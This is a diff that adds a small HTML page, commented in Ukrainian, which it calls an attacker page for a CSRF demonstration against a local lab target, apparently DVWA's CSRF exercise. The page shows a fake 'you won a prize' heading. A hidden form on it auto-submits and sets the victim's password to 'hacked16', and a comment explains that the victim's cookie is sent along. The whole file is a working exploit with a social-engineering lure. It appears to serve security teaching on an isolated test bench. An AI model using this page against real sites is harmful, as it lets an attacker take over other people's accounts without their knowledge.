@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<!-- Сторінка «зловмисника» для демонстрації CSRF (варіант 16).
+     Обслуговується з ІНШОГО сайту: http://localhost:8016 (ціль - http://127.0.0.1:428x).
+     Лише для власного ізольованого стенда. Параметр ?target=4280|4281 -->
+<html lang="uk"><head><meta charset="utf-8"><title>Безкоштовні призи!</title></head>
+<body>
+<h1>Вітаємо! Ви виграли приз…</h1>
+<form id="f" method="GET">
+  <input type="hidden" name="password_new"  value="hacked16">
+  <input type="hidden" name="password_conf" value="hacked16">
+  <input type="hidden" name="Change"        value="Change">
+</form>
+<script>
+  const port = new URLSearchParams(location.search).get("target") || "4280";
+  const f = document.getElementById("f");
+  f.action = "http://127.0.0.1:" + port + "/vulnerabilities/csrf/";
+  f.submit();   // навігація верхнього рівня: cookie без SameSite (= Lax) надсилається
+</script>
+</body></html>
